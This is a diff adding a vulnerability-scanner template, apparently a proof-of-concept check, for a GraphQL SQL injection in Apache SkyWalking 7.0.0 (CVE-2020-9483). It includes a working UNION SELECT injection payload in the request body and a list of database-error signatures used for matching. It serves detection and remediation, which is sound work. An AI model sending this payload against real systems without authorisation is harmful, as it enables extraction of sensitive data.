@@ -1,0 +1,95 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2745
+CVEId: CVE-2020-9483
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /graphql
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "query": "query queryData($duration: Duration!) {globalP99: getLinearIntValues(metric: {name: \"all_p99\", id: \"') UNION ALL SELECT NULL,CONCAT('~', H2VERSION(), '~')--\" }, duration: $duration) {  values { value } }}",
+      "variables": {
+      "duration": {
+      "end": "2020-08-07 1418",
+      "start": "2020-08-07 1417",
+      "step": "MINUTE"
+      }
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - auth-bypass
+  - graphql
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache SkyWalking 7.0.0 graphql SQL注入漏洞 CVE-2020-9483
+    Description: |-
+      腾讯安全威胁情报中心监测到Apache SkyWalking发布更新，修复了一个SQL注入漏洞（编号：CVE-2020-9483）。远程攻击者可通过Apache SkyWalking默认开放的未授权GraphQL接口构造恶意请求包进行注入攻击，成功利用此漏洞可造成敏感数据泄漏。该漏洞等级为高危，腾讯安全专家建议相关企业尽快修复。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: Apache SkyWalking 7.0.0 graphql SQL注入漏洞 CVE-2020-9483
+  en:
+    Name: Apache SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-9483
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
